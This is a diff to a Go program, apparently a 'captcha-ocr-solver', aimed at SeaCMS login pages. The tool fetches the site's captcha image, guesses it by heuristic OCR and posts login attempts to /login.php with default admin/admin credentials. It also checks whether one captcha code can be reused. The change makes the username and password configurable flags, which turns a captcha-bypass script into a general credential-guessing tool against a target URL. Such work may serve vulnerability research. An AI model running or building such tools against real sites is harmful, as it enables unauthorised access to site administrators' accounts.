@@ -222,11 +222,11 @@ func pickGlyph(dark, total, top, bottom, left, right int) rune {
 }
 
 // postLogin envia o POST de login usando a sessão do client.
-func postLogin(client *http.Client, base, validate string) (status int, body string, setCookie []string, bad bool, err error) {
+func postLogin(client *http.Client, base, userid, pwd, validate string) (status int, body string, setCookie []string, bad bool, err error) {
 	form := url.Values{}
 	form.Set("dopost", "login")
-	form.Set("userid", "admin")
-	form.Set("pwd", "admin")
+	form.Set("userid", userid)
+	form.Set("pwd", pwd)
 	form.Set("validate", validate)
 
 	req, err := http.NewRequest(http.MethodPost, strings.TrimRight(base, "/")+"/login.php", strings.NewReader(form.Encode()))
@@ -256,10 +256,14 @@ func clip(s string, n int) string {
 func main() {
 	var (
 		baseURL    string
+		userid     string
+		pwd        string
 		tries      int
 		timeoutSec int
 	)
-	flag.StringVar(&baseURL, "url", "", "URL base do alvo SeaCMS (ex: http://172.20.0.2) [obrigatório]")
+	flag.StringVar(&baseURL, "url", "", "URL base do alvo SeaCMS (ex: http://ALVO) [obrigatório]")
+	flag.StringVar(&userid, "user", "admin", "usuário tentado no login")
+	flag.StringVar(&pwd, "pass", "admin", "senha tentada no login")
 	flag.IntVar(&tries, "tries", 30, "número de tentativas de GET-captcha + POST-login")
 	flag.IntVar(&timeoutSec, "timeout", 15, "timeout HTTP por requisição, em segundos")
 	flag.BoolVar(&jsonOut, "json", false, "emitir NDJSON (um objeto JSON por linha) em vez de texto")
@@ -269,14 +273,14 @@ func main() {
 
 Faz, para cada tentativa, numa MESMA sessão (cookiejar por tentativa):
   GET /include/vdimgck.php  -> decodifica JPEG -> OCR heurístico (palpite 4 chars)
-  POST /login.php           -> dopost=login&userid=admin&pwd=admin&validate=<palpite>
+  POST /login.php           -> dopost=login&userid=<user>&pwd=<pass>&validate=<palpite>
 Depois testa REUSO: 3 POSTs com o MESMO código, sem novo GET de imagem.
 
 Uso:
-  captcha-ocr-solver -url http://172.20.0.2 -tries 30 [-json] [-timeout 15]
+  captcha-ocr-solver -url http://ALVO -tries 30 [-user admin] [-pass admin] [-json] [-timeout 15]
 
 Exemplo:
-  captcha-ocr-solver -url http://172.20.0.2 -tries 30 -json
+  captcha-ocr-solver -url http://ALVO -tries 30 -json
 
 Flags:
 `)
@@ -327,7 +331,7 @@ Flags:
 		}
 		emit(event{Try: t, Phase: "ocr", SessionID: sid, Guess: guess})
 
-		status, body, sc2, bad, err := postLogin(client, baseURL, guess)
+		status, body, sc2, bad, err := postLogin(client, baseURL, userid, pwd, guess)
 		if err != nil {
 			emit(event{Try: t, Phase: "post-login", SessionID: sid, Guess: guess, Error: err.Error()})
 			continue
@@ -357,7 +361,7 @@ Flags:
 			} else {
 				emit(event{Phase: "reuse-ocr", SessionID: sid, Guess: guess, Message: "codigo fixado para reuso"})
 				for r := 1; r <= 3; r++ {
-					status, body, sc2, bad, err := postLogin(client, baseURL, guess)
+					status, body, sc2, bad, err := postLogin(client, baseURL, userid, pwd, guess)
 					if err != nil {
 						emit(event{Try: r, Phase: "reuse-post", SessionID: sid, Guess: guess, Error: err.Error()})
 						continue
